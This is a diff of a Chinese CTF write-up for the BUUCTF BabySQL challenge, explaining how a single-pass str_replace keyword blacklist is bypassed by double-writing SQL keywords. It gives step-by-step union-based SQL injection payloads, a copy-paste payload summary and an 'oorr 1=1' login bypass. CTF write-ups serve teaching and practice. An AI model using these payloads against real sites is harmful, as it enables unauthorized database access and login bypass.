@@ -7,124 +7,144 @@ tags:
   - 黑名单过滤
 categories: buuctf-CTF-web
 ---
-```
+
 # [极客大挑战 2019]BabySQL Writeup
-> 题目来源：BUU CTF / Wetolink 复现环境
-> 考点：字符型SQL注入、str_replace关键词过滤、双写绕过
-> 环境说明：注入点在`password`参数，`username`参数部分复现环境存在异常，优先使用password注入。
+> 来源：BUU CTF
+> 考点：字符型单引号SQL注入、单层 str_replace 黑名单过滤、双写绕过
+> 注入点：**username（用户名输入框）**，密码框随意填写，不是注入点
 
 ## 题目描述
-登录页面，需要输入用户名和密码登录。页面提示做了严格过滤，常规SQL注入关键词被拦截，需要寻找绕过方式拿到flag。
+登录页面，提示网站做了严格关键词过滤。输入单引号会触发 SQL 报错，需要使用双写绕过被过滤关键词，联合查询拿到 flag。
 
 ## 原理知识点
-### 1、后端过滤逻辑
-后端PHP核心过滤伪代码：
+### 1. 后端过滤逻辑
+伪代码：单层一次性替换，非递归、不是正则整词匹配
 ```php
-// 单层一次性字符串替换，将黑名单关键词直接替换为空字符串
-$blacklist = ['union','select','from','where','or','and'];
-foreach ($blacklist as $word){
-    $input = str_replace($word,"",$input);
+$ban = ['union','select','from','where','or','and'];
+foreach($ban as $word){
+    $username = str_replace($word, '', $username);
 }
 ```
 
-> 
-> ⚠️重要：只是普通字符串子串删除，**不是正则整词匹配，不会循环递归过滤**，因此可以使用**双写绕过**。
+### 2. 双写绕过原理
 
-### 2、双写绕过原理
-
-> 
-> 核心思想：**把被过滤的关键词埋在字符串中间，当中间这一份关键词被`str_replace`删除后，剩余左右两部分拼接，还原出原始的恶意关键词**。
+核心：黑名单关键词嵌入字符串中间；中间的关键词被 `str_replace` 删除，左右两段拼接还原出目标关键词。
 
 表格
 
-| 原始关键词 | 双写 payload | 构造逻辑 | 替换后结果 |
-| --- | --- | --- | --- |
-| `or` | `oorr` | `o` + `or` + `r` | 删除中间`or`，拼接得到`or` |
-| `select` | `seselectlect` | `se` + `select` + `lect` | 删除中间`select`，拼接得到`select` |
-| `union` | `ununionion` | `un` + `union` + `ion` | 删除中间`union`，拼接得到`union` |
-| `from` | `frfromom` | `fr` + `from` + `om` | 删除中间`from`，拼接得到`from` |
-| `where` | `whwhereere` | `wh` + `where` + `ere` | 删除中间`where`，拼接得到`where` |
+| 原始关键词 | 双写构造 | 效果 |
+| --- | --- | --- |
+| `union` | `ununionion` | 删除中间 `union` → `union` |
+| `select` | `seselectlect` | 删除中间 `select` → `select` |
+| `from` | `frfromom` | 删除中间 `from` → `from` |
+| `where` | `whwhereere` | 删除中间 `where` → `where` |
+| `or` | `oorr` | 删除中间 `or` → `or` |
 
 > 
-> 注意：如果后端是**循环多次替换**、正则`\b`匹配完整单词，双写绕过直接失效。
+> 限制：如果后端循环多次替换，或者正则完整单词匹配，双写绕过失效。
 
-### 3、SQL 原始语句
+### 3. 原始 SQL 语句
+
+字符型注入，闭合符号为单引号 `'`
 
 ```
 select * from user where username='$username' and password='$password'
 ```
 
-注入点在`password`，属于**单引号闭合字符型注入**。
-
-## 实操解题步骤
+## 解题步骤
 
 > 
-> 建议使用 Burp Suite 抓包 POST 提交 payload，浏览器地址栏 URL 编码容易出错。
-> username 随便填写，所有注入语句全部放在`password`参数。
+> 全部 payload 填写在【用户名】输入框；密码随便填，例如 `1234`。
 
-### 步骤 1：确认注入点
+### ① 确认注入点
 
-传入单引号，触发 SQL 报错，证明 password 存在注入漏洞
-
-- POST 参数：`username=admin&password=1'`
-
-### 步骤 2：order by 判断查询列数
-
-`order`、`by`同样会被过滤，需要双写：`oorrder bbyy`
+用户名输入：
 
 ```
-username=admin&password=1' oorrder bbyy 3 %23
+1'
 ```
 
-访问正常；修改为`4`页面报错，说明查询结果一共 **3 列**。
+页面返回 SQL 报错，确认 username 存在注入，单引号闭合。
 
-### 步骤 3：确认回显位置
+### ② order by 判断列数
 
-使用`-1`让前面的 SQL 查询结果为空，执行 union 联合查询，观察页面回显。
-
-```
-username=admin&password=-1' ununionion seselectlect 1,2,3 %23
-```
-
-页面输出：`Hello 2`、`Your password is 3`
-
-> 
-> 回显点：第 2 列、第 3 列，可以用来输出数据库数据。
-
-### 步骤 4：爆出当前数据库名
+`order`、`by` 需要双写：`oorrder bbyy`
+用户名输入：
 
 ```
-username=admin&password=-1' ununionion seselectlect 1,2,database() frfromom infoorrmation_schema.tables whwhereere table_schema=database() %23
+1' oorrder bbyy 3 #
 ```
 
-得到数据库名：`geek`
+页面正常；改成 4 报错，说明一共 3 列。
 
-### 步骤 5：查询库内全部表名
+### ③ 确定回显位置
 
-```
-username=admin&password=-1' ununionion seselectlect 1,2,group_concat(table_name) frfromom infoorrmation_schema.tables whwhereere table_schema='geek' %23
-```
-
-得到表名：`b4bsql`，flag 存储在这张表。
-
-### 步骤 6：查询表的字段名
+用户名输入：
 
 ```
-username=admin&password=-1' ununionion seselectlect 1,2,group_concat(column_name) frfromom infoorrmation_schema.columns whwhereere table_name='b4bsql' %23
+-1' ununionion seselectlect 1,2,3 #
 ```
 
-得到字段：`id,username,passwoorrd`
+观察页面，第 2、3 列为有效回显位置。
 
-> 
-> `password`属于黑名单关键词，查询字段名时也要双写`passwoorrd`。
+### ④ 爆出当前数据库名
 
-### 步骤 7：获取 flag
+用户名输入：
 
 ```
-username=admin&password=-1' ununionion seselectlect 1,2,group_concat(id,username,passwoorrd) frfromom geek.b4bsql %23
+-1' ununionion seselectlect 1,2,database() frfromom infoorrmation_schema.tables whwhereere table_schema=database() #
 ```
 
-页面回显`passwoorrd`字段内容，拿到 flag。
+### ⑤ 爆表名
+
+用户名输入：
+
+```
+-1' ununionion seselectlect 1,2,group_concat(table_name) frfromom infoorrmation_schema.tables whwhereere table_schema='geek' #
+```
+
+得到表：`b4bsql`
+
+### ⑥ 爆字段名
+
+用户名输入：
+
+```
+-1' ununionion seselectlect 1,2,group_concat(column_name) frfromom infoorrmation_schema.columns whwhereere table_name='b4bsql' #
+```
+
+### ⑦ 查询表内内容，获取 flag
+
+用户名输入：
+
+```
+-1' ununionion seselectlect 1,2,group_concat(id,username,passwoorrd) frfromom geek.b4bsql #
+```
+
+### 补充：万能密码登录（仅登录）
+
+用户名输入：
+
+```
+1' oorr 1=1 #
+```
+
+可以直接登录成功，但不一定直接返回 flag，flag 需要 union 查询获取。
+
+## 页面输入 payload 汇总（直接复制粘贴到用户名框）
+
+```
+1'
+1' oorrder bbyy 3 #
+-1' ununionion seselectlect 1,2,3 #
+-1' ununionion seselectlect 1,2,database() frfromom infoorrmation_schema.tables whwhereere table_schema=database() #
+-1' ununionion seselectlect 1,2,group_concat(table_name) frfromom infoorrmation_schema.tables whwhereere table_schema='geek' #
+-1' ununionion seselectlect 1,2,group_concat(column_name) frfromom infoorrmation_schema.columns whwhereere table_name='b4bsql' #
+-1' ununionion seselectlect 1,2,group_concat(id,username,passwoorrd) frfromom geek.b4bsql #
+1' oorr 1=1 #
+```
+
+### 也可以直接利用burpsuite工具post获取响应包也可以，那样的话，响应的内容更加清楚就不会再页面上看不见所有响应包内信息
 
 ## 补充知识点
 
